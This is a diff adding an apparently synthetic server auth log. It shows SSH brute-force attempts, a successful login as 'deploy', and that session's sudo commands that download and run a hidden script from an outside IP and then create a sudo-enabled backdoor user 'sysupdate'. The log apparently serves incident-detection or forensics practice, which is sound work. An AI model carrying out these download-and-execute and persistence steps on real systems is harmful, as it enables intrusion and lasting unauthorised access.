@@ -1,0 +1,95 @@
+Dec  6 00:17:00 webprod-01 CRON[41037]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 00:17:01 webprod-01 CRON[8673]: pam_unix(cron:session): session closed for user root
+Dec  6 01:12:00 webprod-01 sshd[22222]: Accepted publickey for alice from 10.0.0.15 port 51544 ssh2: ED25519 SHA256:q1Xb0fakeKeyFingerprint
+Dec  6 01:12:01 webprod-01 sshd[63119]: pam_unix(sshd:session): session opened for user alice(uid=1000) by (uid=0)
+Dec  6 01:14:00 webprod-01 sudo:    alice : TTY=pts/0 ; PWD=/home/alice ; USER=root ; COMMAND=/usr/bin/apt update
+Dec  6 01:17:00 webprod-01 CRON[33354]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 01:17:01 webprod-01 CRON[4863]: pam_unix(cron:session): session closed for user root
+Dec  6 02:10:02 webprod-01 sshd[43659]: Failed password for root from 193.95.2.104 port 55875 ssh2
+Dec  6 02:10:19 webprod-01 sshd[54823]: Failed password for root from 193.95.2.104 port 34747 ssh2
+Dec  6 02:10:34 webprod-01 sshd[24965]: Invalid user test from 193.95.2.104 port 36168
+Dec  6 02:10:36 webprod-01 sshd[39193]: Failed password for invalid user test from 193.95.2.104 port 36168 ssh2
+Dec  6 02:10:53 webprod-01 sshd[15070]: Failed password for root from 193.95.2.104 port 63255 ssh2
+Dec  6 02:11:10 webprod-01 sshd[29419]: Failed password for root from 193.95.2.104 port 35632 ssh2
+Dec  6 02:11:27 webprod-01 sshd[16772]: Failed password for ubuntu from 193.95.2.104 port 34578 ssh2
+Dec  6 02:11:44 webprod-01 sshd[4873]: Failed password for root from 193.95.2.104 port 57821 ssh2
+Dec  6 02:11:59 webprod-01 sshd[63092]: Invalid user test from 193.95.2.104 port 38113
+Dec  6 02:12:01 webprod-01 sshd[15630]: Failed password for invalid user test from 193.95.2.104 port 38113 ssh2
+Dec  6 02:12:16 webprod-01 sshd[38821]: Invalid user test from 193.95.2.104 port 34054
+Dec  6 02:12:18 webprod-01 sshd[39374]: Failed password for invalid user test from 193.95.2.104 port 34054 ssh2
+Dec  6 02:12:35 webprod-01 sshd[64979]: Failed password for ubuntu from 193.95.2.104 port 33249 ssh2
+Dec  6 02:12:52 webprod-01 sshd[37481]: Failed password for root from 193.95.2.104 port 33052 ssh2
+Dec  6 02:13:09 webprod-01 sshd[28468]: Failed password for root from 193.95.2.104 port 48979 ssh2
+Dec  6 02:13:26 webprod-01 sshd[38415]: Failed password for root from 193.95.2.104 port 37719 ssh2
+Dec  6 02:13:41 webprod-01 sshd[7753]: Invalid user admin from 193.95.2.104 port 41844
+Dec  6 02:13:43 webprod-01 sshd[39115]: Failed password for invalid user admin from 193.95.2.104 port 41844 ssh2
+Dec  6 02:17:00 webprod-01 CRON[15300]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 02:17:01 webprod-01 CRON[51346]: pam_unix(cron:session): session closed for user root
+Dec  6 02:20:00 webprod-01 sshd[25405]: Invalid user oracle from 112.17.140.107 port 42312
+Dec  6 02:20:02 webprod-01 sshd[7385]: Failed password for invalid user oracle from 112.17.140.107 port 42312 ssh2
+Dec  6 02:21:35 webprod-01 sshd[37986]: Invalid user postgres from 112.17.140.107 port 34114
+Dec  6 02:21:37 webprod-01 sshd[4906]: Failed password for invalid user postgres from 112.17.140.107 port 34114 ssh2
+Dec  6 02:23:10 webprod-01 sshd[33533]: Invalid user git from 112.17.140.107 port 43497
+Dec  6 02:23:12 webprod-01 sshd[45590]: Failed password for invalid user git from 112.17.140.107 port 43497 ssh2
+Dec  6 02:24:45 webprod-01 sshd[29022]: Invalid user jenkins from 112.17.140.107 port 64846
+Dec  6 02:24:47 webprod-01 sshd[51936]: Failed password for invalid user jenkins from 112.17.140.107 port 64846 ssh2
+Dec  6 02:26:20 webprod-01 sshd[31513]: Invalid user ftpuser from 112.17.140.107 port 50587
+Dec  6 02:26:22 webprod-01 sshd[39375]: Failed password for invalid user ftpuser from 112.17.140.107 port 50587 ssh2
+Dec  6 02:27:55 webprod-01 sshd[24696]: Invalid user support from 112.17.140.107 port 59699
+Dec  6 02:27:57 webprod-01 sshd[20645]: Failed password for invalid user support from 112.17.140.107 port 59699 ssh2
+Dec  6 02:29:30 webprod-01 sshd[53060]: Invalid user user from 112.17.140.107 port 46280
+Dec  6 02:29:32 webprod-01 sshd[12781]: Failed password for invalid user user from 112.17.140.107 port 46280 ssh2
+Dec  6 02:31:05 webprod-01 sshd[6364]: Invalid user guest from 112.17.140.107 port 45997
+Dec  6 02:31:07 webprod-01 sshd[38645]: Failed password for invalid user guest from 112.17.140.107 port 45997 ssh2
+Dec  6 02:32:40 webprod-01 sshd[35419]: Invalid user minecraft from 112.17.140.107 port 49677
+Dec  6 02:32:42 webprod-01 sshd[33447]: Failed password for invalid user minecraft from 112.17.140.107 port 49677 ssh2
+Dec  6 02:34:15 webprod-01 sshd[48804]: Invalid user hadoop from 112.17.140.107 port 52510
+Dec  6 02:34:17 webprod-01 sshd[30414]: Failed password for invalid user hadoop from 112.17.140.107 port 52510 ssh2
+Dec  6 02:35:50 webprod-01 sshd[40908]: Invalid user www from 112.17.140.107 port 48870
+Dec  6 02:35:52 webprod-01 sshd[5797]: Failed password for invalid user www from 112.17.140.107 port 48870 ssh2
+Dec  6 02:37:25 webprod-01 sshd[34550]: Invalid user ansible from 112.17.140.107 port 37737
+Dec  6 02:37:27 webprod-01 sshd[28402]: Failed password for invalid user ansible from 112.17.140.107 port 37737 ssh2
+Dec  6 02:48:00 webprod-01 sshd[50619]: Invalid user mysql from 62.84.182.79 port 40810
+Dec  6 02:48:02 webprod-01 sshd[23416]: Failed password for invalid user mysql from 62.84.182.79 port 40810 ssh2
+Dec  6 02:55:00 webprod-01 sshd[62162]: Invalid user postgres from 62.84.182.79 port 39960
+Dec  6 02:55:02 webprod-01 sshd[33044]: Failed password for invalid user postgres from 62.84.182.79 port 39960 ssh2
+Dec  6 03:01:02 webprod-01 sshd[23290]: Failed password for deploy from 221.1.195.6 port 50561 ssh2
+Dec  6 03:01:23 webprod-01 sshd[39952]: Failed password for deploy from 221.1.195.6 port 52949 ssh2
+Dec  6 03:01:42 webprod-01 sshd[39004]: Invalid user admin from 221.1.195.6 port 62550
+Dec  6 03:01:44 webprod-01 sshd[53225]: Failed password for invalid user admin from 221.1.195.6 port 62550 ssh2
+Dec  6 03:02:00 webprod-01 sshd[3569]: Invalid user mysql from 62.84.182.79 port 57636
+Dec  6 03:02:02 webprod-01 sshd[64046]: Failed password for invalid user mysql from 62.84.182.79 port 57636 ssh2
+Dec  6 03:02:05 webprod-01 sshd[5506]: Failed password for deploy from 221.1.195.6 port 59897 ssh2
+Dec  6 03:02:26 webprod-01 sshd[62910]: Failed password for root from 221.1.195.6 port 36133 ssh2
+Dec  6 03:02:47 webprod-01 sshd[32070]: Failed password for deploy from 221.1.195.6 port 47690 ssh2
+Dec  6 03:03:08 webprod-01 sshd[4976]: Failed password for deploy from 221.1.195.6 port 34259 ssh2
+Dec  6 03:03:29 webprod-01 sshd[43410]: Failed password for deploy from 221.1.195.6 port 50290 ssh2
+Dec  6 03:03:50 webprod-01 sshd[19651]: Failed password for deploy from 221.1.195.6 port 59205 ssh2
+Dec  6 03:05:41 webprod-01 sshd[47964]: Accepted password for deploy from 221.1.195.6 port 41822 ssh2
+Dec  6 03:05:42 webprod-01 sshd[26283]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Dec  6 03:06:44 webprod-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/id
+Dec  6 03:07:11 webprod-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/curl -s http://203.0.113.50/x.sh -o /tmp/.cache.sh
+Dec  6 03:07:41 webprod-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/bin/bash /tmp/.cache.sh
+Dec  6 03:08:21 webprod-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/useradd -m -s /bin/bash sysupdate
+Dec  6 03:08:21 webprod-01 useradd[59133]: new user: name=sysupdate, UID=1002, GID=1002, home=/home/sysupdate, shell=/bin/bash, from=/dev/pts/1
+Dec  6 03:08:41 webprod-01 sudo:   deploy : TTY=pts/1 ; PWD=/home/deploy ; USER=root ; COMMAND=/usr/sbin/usermod -aG sudo sysupdate
+Dec  6 03:09:00 webprod-01 sshd[51106]: Invalid user redis from 62.84.182.79 port 35086
+Dec  6 03:09:02 webprod-01 sshd[37574]: Failed password for invalid user redis from 62.84.182.79 port 35086 ssh2
+Dec  6 03:14:41 webprod-01 sshd[44820]: Received disconnect from 221.1.195.6 port 41822:11: disconnected by user
+Dec  6 03:17:00 webprod-01 CRON[19837]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 03:17:01 webprod-01 CRON[9476]: pam_unix(cron:session): session closed for user root
+Dec  6 04:17:00 webprod-01 CRON[49389]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 04:17:01 webprod-01 CRON[17227]: pam_unix(cron:session): session closed for user root
+Dec  6 05:17:00 webprod-01 CRON[27076]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 05:17:01 webprod-01 CRON[26621]: pam_unix(cron:session): session closed for user root
+Dec  6 06:17:00 webprod-01 CRON[61084]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 06:17:01 webprod-01 CRON[58109]: pam_unix(cron:session): session closed for user root
+Dec  6 07:17:00 webprod-01 CRON[33539]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 07:17:01 webprod-01 CRON[6280]: pam_unix(cron:session): session closed for user root
+Dec  6 08:17:00 webprod-01 CRON[11902]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 08:17:01 webprod-01 CRON[30437]: pam_unix(cron:session): session closed for user root
+Dec  6 08:31:02 webprod-01 sshd[2478]: Failed password for alice from 192.168.1.50 port 52741 ssh2
+Dec  6 08:31:08 webprod-01 sshd[24295]: Failed password for alice from 192.168.1.50 port 60257 ssh2
+Dec  6 08:31:15 webprod-01 sshd[12013]: Accepted password for alice from 192.168.1.50 port 50122 ssh2
+Dec  6 09:17:00 webprod-01 CRON[27322]: pam_unix(cron:session): session opened for user root(uid=0) by (uid=0)
+Dec  6 09:17:01 webprod-01 CRON[37008]: pam_unix(cron:session): session closed for user root
